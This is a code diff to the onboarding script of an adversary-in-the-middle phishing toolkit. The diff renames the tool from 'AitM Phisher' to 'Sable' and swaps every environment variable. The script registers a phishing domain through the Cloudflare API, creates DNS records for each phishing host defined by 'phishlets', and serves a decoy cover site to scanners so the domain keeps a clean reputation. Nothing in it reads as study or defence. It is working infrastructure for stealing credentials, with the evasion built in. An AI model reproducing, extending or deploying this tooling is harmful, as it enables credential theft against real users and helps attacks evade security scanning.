@@ -2,11 +2,11 @@
 
 // Onboarding wizard: domain + Cloudflare token -> live, idempotent.
 //
-//   AITM_DOMAIN=phish.example.com AITM_CF_TOKEN=cfut_... node scripts/onboard.cjs
+//   SABLE_DOMAIN=phish.example.com SABLE_CF_TOKEN=cfut_... node scripts/onboard.cjs
 //   (or: node scripts/onboard.cjs <domain> <token>)
 //
 // Dashboard credentials are optional and, if omitted, are generated once and
-// kept: pass --admin-user/--admin-pass (or AITM_ADMIN_USER/AITM_ADMIN_PASS) to
+// kept: pass --admin-user/--admin-pass (or SABLE_ADMIN_USER/SABLE_ADMIN_PASS) to
 // choose your own. `serve.cjs` also reads those env vars directly, so they can
 // be set later in `.env` without re-onboarding.
 //
@@ -29,8 +29,8 @@ const { prettify } = require('../src/main/proxy/cloak');
 const { dataDir, certDir } = require('../src/main/paths');
 
 const PROCESS_ARGS = process.argv.slice(2);
-const DOMAIN = (PROCESS_ARGS[0] || process.env.AITM_DOMAIN || '').trim().toLowerCase();
-const TOKEN = (PROCESS_ARGS[1] && !PROCESS_ARGS[1].startsWith('--') ? PROCESS_ARGS[1] : process.env.AITM_CF_TOKEN || '').trim();
+const DOMAIN = (PROCESS_ARGS[0] || process.env.SABLE_DOMAIN || '').trim().toLowerCase();
+const TOKEN = (PROCESS_ARGS[1] && !PROCESS_ARGS[1].startsWith('--') ? PROCESS_ARGS[1] : process.env.SABLE_CF_TOKEN || '').trim();
 
 function flag(name) {
   const i = process.argv.indexOf(`--${name}`);
@@ -38,12 +38,12 @@ function flag(name) {
 }
 // Optional chosen dashboard credentials (flag > env). Blank falls back to the
 // existing setup.json value, then to 'admin' + a generated password.
-const ADMIN_USER_ARG = String(flag('admin-user') || process.env.AITM_ADMIN_USER || '').trim();
-const ADMIN_PASS_ARG = flag('admin-pass') || process.env.AITM_ADMIN_PASS || '';
+const ADMIN_USER_ARG = String(flag('admin-user') || process.env.SABLE_ADMIN_USER || '').trim();
+const ADMIN_PASS_ARG = flag('admin-pass') || process.env.SABLE_ADMIN_PASS || '';
 
 function die(msg) { console.error(`\n✖ ${msg}\n`); process.exit(1); }
-if (!DOMAIN) die('no domain (set AITM_DOMAIN or pass arg 1)');
-if (!TOKEN) die('no Cloudflare token (set AITM_CF_TOKEN or pass arg 2)');
+if (!DOMAIN) die('no domain (set SABLE_DOMAIN or pass arg 1)');
+if (!TOKEN) die('no Cloudflare token (set SABLE_CF_TOKEN or pass arg 2)');
 if (!/^[a-z0-9.-]+\.[a-z]{2,}$/.test(DOMAIN)) die(`"${DOMAIN}" does not look like a domain`);
 
 function httpsJson(url) {
@@ -58,10 +58,10 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
 (async () => {
   fs.mkdirSync(dataDir(), { recursive: true });
-  console.log(`\nAitM Phisher onboarder\n  domain : ${DOMAIN}\n  data   : ${dataDir()}\n`);
+  console.log(`\nSable onboarder\n  domain : ${DOMAIN}\n  data   : ${dataDir()}\n`);
 
   // --- 1. public IP + zone -------------------------------------------------
-  let ip = (process.env.AITM_IP || '').trim();
+  let ip = (process.env.SABLE_IP || '').trim();
   if (!ip) ip = (await httpsJson('https://api.ipify.org?format=json')).ip;
   console.log(`  public ip: ${ip}`);
 
@@ -71,11 +71,11 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
   console.log('  ✓ zone found');
 
   // --- 2. reconcile DNS ----------------------------------------------------
-  // Proxy mode (`AITM_CF_PROXIED=1` / `--proxied`) creates one record per phish
+  // Proxy mode (`SABLE_CF_PROXIED=1` / `--proxied`) creates one record per phish
   // host so Total TLS can certify the deep names; grey mode keeps just the pair.
   const proxied = PROCESS_ARGS.includes('--grey') ? false
     : PROCESS_ARGS.includes('--proxied') ? true
-      : process.env.AITM_CF_PROXIED ? process.env.AITM_CF_PROXIED !== '0' : false;
+      : process.env.SABLE_CF_PROXIED ? process.env.SABLE_CF_PROXIED !== '0' : false;
   const hosts = proxied ? phishHosts({
     phishletDir: path.resolve(__dirname, '..', 'phishlets'),
     certDir: certDir(),
@@ -149,8 +149,8 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
     // Plausible cover site served to scanners / bare visits (reputation).
     cover: setup.cover || { enabled: true, org: prettify(DOMAIN), tagline: 'Sign in to your account' },
     turnstile: {
-      siteKey: process.env.AITM_TURNSTILE_SITEKEY || (setup.turnstile && setup.turnstile.siteKey) || '',
-      secret: process.env.AITM_TURNSTILE_SECRET || (setup.turnstile && setup.turnstile.secret) || ''
+      siteKey: process.env.SABLE_TURNSTILE_SITEKEY || (setup.turnstile && setup.turnstile.siteKey) || '',
+      secret: process.env.SABLE_TURNSTILE_SECRET || (setup.turnstile && setup.turnstile.secret) || ''
     }
   });
   fs.writeFileSync(setupFile, JSON.stringify(setup, null, 2));
